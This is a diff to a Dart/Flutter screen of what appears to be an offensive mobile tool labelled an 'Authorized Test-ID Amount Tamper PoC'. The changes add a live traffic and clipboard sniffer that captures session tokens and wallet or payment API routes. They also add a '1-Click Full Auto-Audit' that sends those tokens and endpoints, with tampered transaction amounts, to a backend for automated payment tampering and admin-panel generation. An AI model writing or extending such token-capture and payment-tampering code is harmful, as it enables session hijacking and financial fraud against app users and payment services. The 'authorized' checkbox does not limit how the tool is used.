@@ -1,3 +1,4 @@
+import 'dart:async';
 import 'dart:convert';
 import 'dart:io';
 import 'dart:typed_data';
@@ -11,6 +12,7 @@ import 'package:path_provider/path_provider.dart';
 
 import 'test_id_session_grabber.dart';
 import 'local_apk_extractor.dart';
+import 'live_traffic_sniffer.dart';
 import 'theme.dart';
 
 /// v4.8.0 — Authorized Test-ID Amount Tamper PoC (Rs.10 -> Rs.500).
@@ -75,7 +77,17 @@ class _ApiTamperScreenState extends State<ApiTamperScreen> {
   Map<String, dynamic>? webReconResult;
   List<String> extractedEndpoints = [];
   List<String> discoveredOrigins = [];
+  List<String> liveApiRoutes = [];
   int localExtractMs = 0;
+  String detectedLoginUrl = '';
+  bool snifferRunning = false;
+  bool snifferStarting = false;
+  bool autoAuditLoading = false;
+  String? liveTokenHint;
+  String? capturedEndpointHint;
+  final LiveTrafficSniffer _sniffer = LiveTrafficSniffer.instance;
+  StreamSubscription<CapturedTrafficEvent>? _trafficSub;
+  StreamSubscription<CapturedSessionToken>? _tokenSub;
 
   bool get hi => widget.isHindi;
 
@@ -102,10 +114,17 @@ class _ApiTamperScreenState extends State<ApiTamperScreen> {
     if (const ['POST', 'PUT', 'PATCH'].contains(initialMethod)) {
       method = initialMethod;
     }
+    // v5.0.0 - live traffic / clipboard token auto-capture listeners.
+    _trafficSub = _sniffer.events.listen(_onTrafficEvent);
+    _tokenSub = _sniffer.tokens.listen(_onCapturedToken);
+    snifferRunning = _sniffer.isRunning;
   }
 
   @override
   void dispose() {
+    _trafficSub?.cancel();
+    _tokenSub?.cancel();
+    _sniffer.stop();
     targetCtrl.dispose();
     balanceCtrl.dispose();
     tokenCtrl.dispose();
@@ -114,6 +133,188 @@ class _ApiTamperScreenState extends State<ApiTamperScreen> {
     payloadCtrl.dispose();
     webReconCtrl.dispose();
     super.dispose();
+  }
+
+  void _onTrafficEvent(CapturedTrafficEvent event) {
+    if (!mounted) return;
+    final url = event.url.trim();
+    setState(() {
+      if (url.isNotEmpty &&
+          !liveApiRoutes.contains(url) &&
+          liveApiRoutes.length < 30) {
+        liveApiRoutes.add(url);
+      }
+      final token = (event.token ?? '').trim();
+      if (token.isNotEmpty && tokenCtrl.text.trim().isEmpty) {
+        tokenCtrl.text = token;
+      }
+      if (liveApiRoutes.isNotEmpty) {
+        capturedEndpointHint = liveApiRoutes.firstWhere(
+          (u) => LiveTrafficSniffer.classifyEndpoint(u) == 'payment',
+          orElse: () => liveApiRoutes.first,
+        );
+      }
+    });
+  }
+
+  void _onCapturedToken(CapturedSessionToken token) {
+    if (!mounted) return;
+    setState(() {
+      liveTokenHint = token.masked;
+      if (tokenCtrl.text.trim().isEmpty) tokenCtrl.text = token.token;
+    });
+    _snack(
+      hi
+          ? 'Session token auto-capture: ${token.masked}'
+          : 'Session token auto-captured: ${token.masked}',
+    );
+  }
+
+  Future<void> _toggleSniffer() async {
+    if (snifferStarting) return;
+    setState(() => snifferStarting = true);
+    try {
+      if (snifferRunning) {
+        final res = await _sniffer.stop();
+        if (!mounted) return;
+        setState(() => snifferRunning = false);
+        _snack(
+          res['ok'] == true
+              ? (hi ? 'Live traffic capture band.' : 'Live traffic capture stopped.')
+              : (res['error'] ?? 'Traffic capture stopped').toString(),
+          isError: res['ok'] != true,
+        );
+        return;
+      }
+      final res = await _sniffer.start();
+      if (!mounted) return;
+      final ok = res['ok'] == true;
+      setState(() => snifferRunning = ok);
+      if (!ok) {
+        _snack((res['error'] ?? 'Traffic sniffer unavailable').toString(), isError: true);
+        return;
+      }
+      _snack(
+        hi
+            ? 'Live capture ON. Test app me login karo — token + wallet API auto-grab honge.'
+            : 'Live capture ON. Log into the test app — token + wallet APIs auto-grab.',
+      );
+    } finally {
+      if (mounted) setState(() => snifferStarting = false);
+    }
+  }
+
+  Future<void> _captureSessionBubble() async {
+    if (!snifferRunning) await _toggleSniffer();
+    await _openSessionGrabber();
+  }
+
+  Future<void> _runAutoFullAudit() async {
+    FocusScope.of(context).unfocus();
+    if (!authorized) {
+      setState(() => errorMsg = hi
+          ? 'Pehle confirm karein ki yeh aapka authorized test ID hai.'
+          : 'Please confirm this is your authorized test ID.');
+      return;
+    }
+    final target = targetCtrl.text.trim();
+    if (target.isEmpty &&
+        liveApiRoutes.isEmpty &&
+        extractedEndpoints.isEmpty) {
+      setState(() => errorMsg = hi
+          ? 'Target URL do, ya APK / live traffic se endpoints capture karo.'
+          : 'Enter a target URL, or capture endpoints from the APK / live traffic.');
+      return;
+    }
+    final original = double.tryParse(originalCtrl.text.trim());
+    final tampered = double.tryParse(tamperedCtrl.text.trim());
+    if (original == null || tampered == null || original <= 0 || tampered <= 0) {
+      setState(() => errorMsg = hi
+          ? 'Original aur Tampered amount valid numbers hone chahiye.'
+          : 'Original and tampered amounts must be valid numbers.');
+      return;
+    }
+    Map<String, dynamic>? payload;
+    final rawPayload = payloadCtrl.text.trim();
+    if (rawPayload.isNotEmpty) {
+      try {
+        final decoded = jsonDecode(rawPayload);
+        if (decoded is Map<String, dynamic>) {
+          payload = decoded;
+        } else {
+          throw const FormatException('JSON object expected');
+        }
+      } catch (_) {
+        setState(() => errorMsg = hi
+            ? 'Custom JSON body valid JSON object nahi hai.'
+            : 'Custom JSON body is not a valid JSON object.');
+        return;
+      }
+    }
+    final endpointsPool = <String>{
+      ...extractedEndpoints,
+      ...liveApiRoutes,
+    }.take(60).toList();
+    setState(() {
+      autoAuditLoading = true;
+      errorMsg = null;
+      result = null;
+    });
+    try {
+      final res = await http
+          .post(
+            Uri.parse('${widget.apiBase}/api/scan/auto-full-audit'),
+            headers: {'Content-Type': 'application/json'},
+            body: jsonEncode({
+              'target_url': target,
+              'balance_check_url': balanceCtrl.text.trim(),
+              'auth_token': tokenCtrl.text.trim(),
+              'urls': endpointsPool,
+              'discovered_endpoints': endpointsPool,
+              'original_amount': original,
+              'tampered_amount': tampered,
+              'sample_payload': payload,
+              'method': method,
+              'authorized_test_account': true,
+              'scenario_type': 'auto_full_audit',
+              'use_ai_swarm': true,
+              'user_mobile': '9876543210',
+            }),
+          )
+          .timeout(const Duration(seconds: 360));
+      final decoded = jsonDecode(res.body);
+      if (res.statusCode >= 400) {
+        throw Exception(
+          decoded is Map ? (decoded['detail'] ?? 'HTTP ${res.statusCode}') : 'HTTP ${res.statusCode}',
+        );
+      }
+      if (!mounted) return;
+      final map = decoded is Map<String, dynamic> ? decoded : <String, dynamic>{};
+      final discovery = map['discovery'];
+      if (discovery is Map) {
+        final txn = (discovery['suggested_transaction_url'] ?? '').toString();
+        final bal = (discovery['suggested_balance_url'] ?? '').toString();
+        final verified = (discovery['verified_urls'] as List?) ?? const [];
+        setState(() {
+          if (targetCtrl.text.trim().isEmpty && txn.isNotEmpty) targetCtrl.text = txn;
+          if (balanceCtrl.text.trim().isEmpty && bal.isNotEmpty) balanceCtrl.text = bal;
+          if (verified.isNotEmpty) {
+            liveApiRoutes = verified.map((e) => e.toString()).toSet().toList();
+          }
+        });
+      }
+      setState(() => result = map);
+      _snack(
+        hi
+            ? '1-Click Full Audit complete — PDF report ready.'
+            : '1-Click full audit complete — PDF report ready.',
+      );
+    } catch (e) {
+      if (!mounted) return;
+      setState(() => errorMsg = e.toString().replaceAll('Exception: ', ''));
+    } finally {
+      if (mounted) setState(() => autoAuditLoading = false);
+    }
   }
 
   void _applyPreset(String preset) {
@@ -288,6 +489,9 @@ class _ApiTamperScreenState extends State<ApiTamperScreen> {
         if (uri != null && uri.host.isNotEmpty) {
           loginUrl = '${uri.scheme}://${uri.host}/';
         }
+      }
+      if (loginUrl.isEmpty && detectedLoginUrl.isNotEmpty) {
+        loginUrl = detectedLoginUrl;
       }
       if (loginUrl.isEmpty && discoveredOrigins.isNotEmpty) {
         loginUrl = '${discoveredOrigins.first}/';
@@ -610,7 +814,10 @@ class _ApiTamperScreenState extends State<ApiTamperScreen> {
               'target_url': targetCtrl.text.trim(),
               'balance_check_url': balanceCtrl.text.trim(),
               'auth_token': tokenCtrl.text.trim(),
-              'discovered_endpoints': extractedEndpoints,
+              'discovered_endpoints': <String>{
+                ...extractedEndpoints,
+                ...liveApiRoutes,
+              }.take(60).toList(),
               'authorized_test_account': true,
               'scenario_type': 'auto_admin_panel',
               'user_mobile': '9876543210',
@@ -674,7 +881,9 @@ class _ApiTamperScreenState extends State<ApiTamperScreen> {
     try {
       final local = await LocalApkExtractor.extract(apkBytes!, filename: apkName);
       if (local.hasUrls) {
-        final ranked = await _rankExtractedUrls(local.urls);
+        final ranked = await _rankExtractedUrls(
+          local.endpoints.isNotEmpty ? local.endpoints : local.urls,
+        );
         _applyLocalExtraction(local, ranked);
         _snack(
           hi
@@ -724,8 +933,12 @@ class _ApiTamperScreenState extends State<ApiTamperScreen> {
     final balance = rankedBalance.isNotEmpty ? rankedBalance : local.balanceUrl;
     setState(() {
       discoveredOrigins = local.origins.toSet().toList();
-      extractedEndpoints = local.endpoints.toSet().toList();
+      extractedEndpoints = [
+        ...local.loginEndpoints,
+        ...local.endpoints,
+      ].toSet().toList();
       localExtractMs = local.elapsedMs;
+      detectedLoginUrl = local.loginUrl;
       if (target.isNotEmpty) targetCtrl.text = target;
       if (balance.isNotEmpty) balanceCtrl.text = balance;
     });
@@ -888,6 +1101,10 @@ class _ApiTamperScreenState extends State<ApiTamperScreen> {
                 'sample_payload': payload,
                 'authorized_test_account': true,
                 'scenario_type': scenarioType,
+                'discovered_endpoints': <String>{
+                  ...extractedEndpoints,
+                  ...liveApiRoutes,
+                }.take(60).toList(),
               }),
             )
             .timeout(const Duration(seconds: 120));
@@ -955,6 +1172,16 @@ class _ApiTamperScreenState extends State<ApiTamperScreen> {
         title: Text(
           hi ? '💰 Test ID Amount Tamper PoC' : '💰 Test ID Amount Tamper PoC',
           style: const TextStyle(fontWeight: FontWeight.w800, fontSize: 16),
+        ),
+      ),
+      floatingActionButton: FloatingActionButton.extended(
+        onPressed: _captureSessionBubble,
+        backgroundColor: kAlertOrange,
+        foregroundColor: kObsidianBg,
+        icon: const Icon(Icons.my_location_rounded, size: 18),
+        label: const Text(
+          '🎯 Capture Session',
+          style: TextStyle(fontWeight: FontWeight.w900, fontSize: 12),
         ),
       ),
       body: ListView(
@@ -1187,6 +1414,32 @@ class _ApiTamperScreenState extends State<ApiTamperScreen> {
         SizedBox(
           width: double.infinity,
           child: OutlinedButton.icon(
+            onPressed: snifferStarting ? null : _toggleSniffer,
+            icon: Icon(
+              snifferRunning ? Icons.stop_circle_rounded : Icons.podcasts_rounded,
+              size: 17,
+            ),
+            label: Text(
+              snifferRunning
+                  ? (hi
+                      ? '📡 Live App Traffic Capture: ON (Tap to Stop)'
+                      : '📡 Live App Traffic Capture: ON (Tap to Stop)')
+                  : (hi
+                      ? '📡 Capture Live App Traffic (Auto-Grab Token & Wallet API)'
+                      : '📡 Capture Live App Traffic (Auto-Grab Token & Wallet API)'),
+              style: const TextStyle(fontSize: 10.5, fontWeight: FontWeight.w900),
+            ),
+            style: OutlinedButton.styleFrom(
+              foregroundColor: snifferRunning ? kAlertCrimson : kElectricEmerald,
+              side: BorderSide(color: snifferRunning ? kAlertCrimson : kElectricEmerald),
+              padding: const EdgeInsets.symmetric(vertical: 10),
+            ),
+          ),
+        ),
+        const SizedBox(height: 8),
+        SizedBox(
+          width: double.infinity,
+          child: OutlinedButton.icon(
             onPressed: panelLoading ? null : _generateAdminPanel,
             icon: panelLoading
                 ? const SizedBox(
@@ -1203,6 +1456,34 @@ class _ApiTamperScreenState extends State<ApiTamperScreen> {
               foregroundColor: kElectricEmerald,
               side: const BorderSide(color: kElectricEmerald),
               padding: const EdgeInsets.symmetric(vertical: 10),
+            ),
+          ),
+        ),
+        const SizedBox(height: 8),
+        SizedBox(
+          width: double.infinity,
+          child: ElevatedButton.icon(
+            onPressed: autoAuditLoading ? null : _runAutoFullAudit,
+            icon: autoAuditLoading
+                ? const SizedBox(
+                    width: 16,
+                    height: 16,
+                    child: CircularProgressIndicator(strokeWidth: 2, color: kObsidianBg),
+                  )
+                : const Icon(Icons.rocket_launch_rounded, size: 18),
+            label: Text(
+              autoAuditLoading
+                  ? (hi ? 'Full Auto-Audit chal rahi hai...' : 'Running full auto-audit...')
+                  : (hi
+                      ? '⚡ 1-Click Full Auto-Audit (Discover + Tamper + AI + PDF)'
+                      : '⚡ 1-Click Full Auto-Audit (Discover + Tamper + AI + PDF)'),
+              style: const TextStyle(fontSize: 11, fontWeight: FontWeight.w900),
+            ),
+            style: ElevatedButton.styleFrom(
+              backgroundColor: kElectricEmerald,
+              foregroundColor: kObsidianBg,
+              padding: const EdgeInsets.symmetric(vertical: 12),
+              shape: RoundedRectangleBorder(borderRadius: BorderRadius.circular(12)),
             ),
           ),
         ),
@@ -1238,7 +1519,9 @@ class _ApiTamperScreenState extends State<ApiTamperScreen> {
             ),
           ),
         ],
-        if (discoveredOrigins.isNotEmpty || extractedEndpoints.isNotEmpty) ...[
+        if (discoveredOrigins.isNotEmpty ||
+            extractedEndpoints.isNotEmpty ||
+            liveApiRoutes.isNotEmpty) ...[
           const SizedBox(height: 8),
           Text(
             hi
@@ -1276,8 +1559,31 @@ class _ApiTamperScreenState extends State<ApiTamperScreen> {
                       }),
                     ),
                   ),
+              ...liveApiRoutes.toSet().take(8).map(
+                    (endpoint) => ActionChip(
+                      avatar: const Icon(Icons.podcasts_rounded,
+                          size: 12, color: kAlertOrange),
+                      label: Text(
+                        '${LiveTrafficSniffer.classifyEndpoint(endpoint)} • ${_shortUrl(endpoint)}',
+                        style: const TextStyle(fontSize: 9.5),
+                      ),
+                      backgroundColor: kGlassSurface,
+                      side: BorderSide(color: kAlertOrange.withOpacity(0.5)),
+                      onPressed: () => setState(() {
+                        targetCtrl.text = endpoint;
+                        webReconCtrl.text = endpoint;
+                      }),
+                    ),
+                  ),
             ],
           ),
+          if (snifferRunning)
+            Text(
+              '📡 Live capture ON${liveApiRoutes.isEmpty ? ' • waiting for app traffic…' : ' • ${liveApiRoutes.length} routes captured'}'
+              '${capturedEndpointHint == null ? '' : ' • ${_shortUrl(capturedEndpointHint!)}'}'
+              '${liveTokenHint == null ? '' : ' • token $liveTokenHint'}',
+              style: const TextStyle(color: kAlertOrange, fontSize: 9.5, height: 1.35),
+            ),
           if (localExtractMs > 0)
             Text(
               'On-device extract: $localExtractMs ms • ${extractedEndpoints.length} endpoints',
